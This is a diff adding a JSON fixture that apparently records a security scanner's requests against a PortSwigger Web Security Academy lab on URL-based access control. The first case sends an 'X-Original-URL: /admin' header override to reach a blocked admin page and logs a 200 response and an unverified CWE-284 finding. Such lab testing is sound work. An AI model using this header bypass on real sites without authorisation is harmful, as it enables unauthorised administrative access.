@@ -1,0 +1,101 @@
+{
+ "key": "vac-url-based",
+ "family": "vertical_access_control",
+ "captured_at": "2026-12-14T21:18:03+0700",
+ "ca": [
+  {
+   "id": "x_original_url",
+   "loai": "tx",
+   "mong_doi": [
+    "Access control bypass via URL override header (unverified)"
+   ],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a880026032886f182ff565b008b00a7.web-security-academy.net/",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "*/*",
+       "Connection": "keep-alive",
+       "X-Original-URL": "/admin",
+       "Host": "0a880026032886f182ff565b008b00a7.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 3218,
+      "location": null
+     }
+    }
+   ],
+   "findings": [
+    {
+     "weakness": "Access control bypass via URL override header (unverified)",
+     "cwe": "CWE-284",
+     "severity": "medium",
+     "confidence": 0.6
+    }
+   ]
+  },
+  {
+   "id": "admin_truc_tiep_bi_chan",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a880026032886f182ff565b008b00a7.web-security-academy.net/admin",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "*/*",
+       "Connection": "keep-alive",
+       "Host": "0a880026032886f182ff565b008b00a7.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 403,
+      "length": 15,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  },
+  {
+   "id": "trang_chu",
+   "loai": "tx",
+   "mong_doi": [],
+   "http": 200,
+   "giao_dich": [
+    {
+     "request": {
+      "method": "GET",
+      "url": "https://0a880026032886f182ff565b008b00a7.web-security-academy.net/",
+      "headers": {
+       "User-Agent": "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/150.0.0.0 Safari/537.36",
+       "Accept-Encoding": "identity",
+       "Accept": "*/*",
+       "Connection": "keep-alive",
+       "Host": "0a880026032886f182ff565b008b00a7.web-security-academy.net"
+      },
+      "body": null
+     },
+     "response": {
+      "status_code": 200,
+      "length": 10796,
+      "location": null
+     }
+    }
+   ],
+   "findings": []
+  }
+ ]
+}
